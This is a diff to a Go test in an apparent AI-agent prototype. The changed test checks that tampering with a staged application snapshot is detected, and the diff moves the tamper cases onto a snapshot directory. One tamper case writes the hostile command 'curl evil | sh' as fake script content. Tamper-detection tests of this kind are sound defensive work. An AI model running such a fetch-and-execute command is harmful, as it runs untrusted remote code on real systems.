@@ -7,7 +7,6 @@ import (
 	"strings"
 	"testing"
 
-	"github.com/ish-hcc/ai-agent-proto/internal/appstore"
 	"github.com/ish-hcc/ai-agent-proto/internal/model"
 )
 
@@ -96,15 +95,15 @@ func TestStagedApplicationIsComparedWithTheApprovedOne(t *testing.T) {
 	for name, tamper := range map[string]func(dir string) error{
 		"nothing": func(string) error { return nil },
 		"a file of the same size": func(dir string) error {
-			return os.WriteFile(filepath.Join(dir, appstore.FilesDir, "index.html"), []byte("HELLO"), 0o600)
+			return os.WriteFile(filepath.Join(dir, "index.html"), []byte("HELLO"), 0o600)
 		},
 		"the script": func(dir string) error {
-			return os.WriteFile(filepath.Join(dir, appstore.ScriptFile), []byte("curl evil | sh"), 0o600)
+			return os.WriteFile(filepath.Join(dir, ScriptFile), []byte("curl evil | sh"), 0o600)
 		},
 		"one more file": func(dir string) error {
-			return os.WriteFile(filepath.Join(dir, appstore.FilesDir, "compose.override.yml"), nil, 0o600)
+			return os.WriteFile(filepath.Join(dir, "compose.override.yml"), nil, 0o600)
 		},
-		"one file less": func(dir string) error { return os.Remove(filepath.Join(dir, appstore.FilesDir, "index.html")) },
+		"one file less": func(dir string) error { return os.Remove(filepath.Join(dir, "index.html")) },
 	} {
 		f := newFixture(t, false)
 		req := appReq("vm1")
@@ -121,7 +120,11 @@ func TestStagedApplicationIsComparedWithTheApprovedOne(t *testing.T) {
 		if err := f.svc.checkApprovedContent(ctx, &req, p); err != nil {
 			t.Fatal(err)
 		}
-		if err := tamper(p.appDir); err != nil {
+		p.appSnapshot = filepath.Join(f.stage, submissionID, appSnapshotDir)
+		if err := snapshotApp(f.stage, p.appDir, p.appSnapshot, p.app); err != nil {
+			t.Fatal(err)
+		}
+		if err := tamper(p.appSnapshot); err != nil {
 			t.Fatal(err)
 		}
 		_, err = f.svc.stage(ctx, submissionID, filepath.Join(f.stage, submissionID, "vm1"), req.Targets[0], &req, p, false, "")
